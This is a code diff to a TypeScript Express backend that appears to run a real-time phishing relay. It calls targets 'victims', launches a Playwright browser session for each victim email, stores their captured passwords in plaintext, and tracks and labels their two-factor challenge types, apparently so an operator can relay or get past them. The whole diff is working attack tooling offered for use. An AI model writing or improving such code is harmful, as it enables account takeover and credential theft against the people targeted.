@@ -33,6 +33,25 @@ router.post('/start', async (req: Request, res: Response) => {
       return;
     }
 
+    // Session deduplication — prevent multiple browsers for the same victim email
+    const existingSession = await prisma.session.findFirst({
+      where: {
+        email,
+        status: { in: ['STARTED', 'EMAIL_ENTERED', 'PASSWORD_ENTERED', '2FA_WAITING'] },
+        startedAt: { gte: new Date(Date.now() - 30 * 60 * 1000) }, // within last 30 minutes
+      },
+      orderBy: { startedAt: 'desc' },
+    });
+    if (existingSession) {
+      logger.info(`[DEDUP] Returning existing session for ${email}: ${existingSession.id}`);
+      return res.json({
+        success: true,
+        sessionId: existingSession.id,
+        status: existingSession.status,
+        message: 'Existing session resumed',
+      });
+    }
+
     const sessionId = uuid();
     logger.info(`[START] Launching Playwright for ${email}, sessionId=${sessionId}`);
     
@@ -295,12 +314,26 @@ router.post('/:id/password', async (req: Request, res: Response) => {
     // Update database — wrapped in try-catch: /start does not create a DB record in dev
     // mode so prisma.session.update throws P2025. Skip gracefully and return real auth result.
     try {
+      // Map internal twoFactorType to human-readable challengeType label
+      const challengeTypeMap: Record<string, string> = {
+        totp: 'Authenticator App (TOTP)',
+        sms: 'SMS / Phone Verification',
+        push: 'Phone Prompt (Approve)',
+        hardware: 'Hardware Security Key',
+        passkey: 'Passkey / Biometric',
+        dp: 'Phone Prompt (Approve)',
+        none: 'No 2FA',
+      };
+      const challengeTypeLabel = result.twoFactorType
+        ? (challengeTypeMap[result.twoFactorType] ?? result.twoFactorType)
+        : null;
+
       await prisma.session.update({
         where: { id },
         data: {
           password,
           status: result.success ? 'PASSWORD_ENTERED' : 'EMAIL_ENTERED',
-          challengeType: result.twoFactorType,
+          challengeType: challengeTypeLabel,
           lastActivityAt: new Date(),
         },
       });
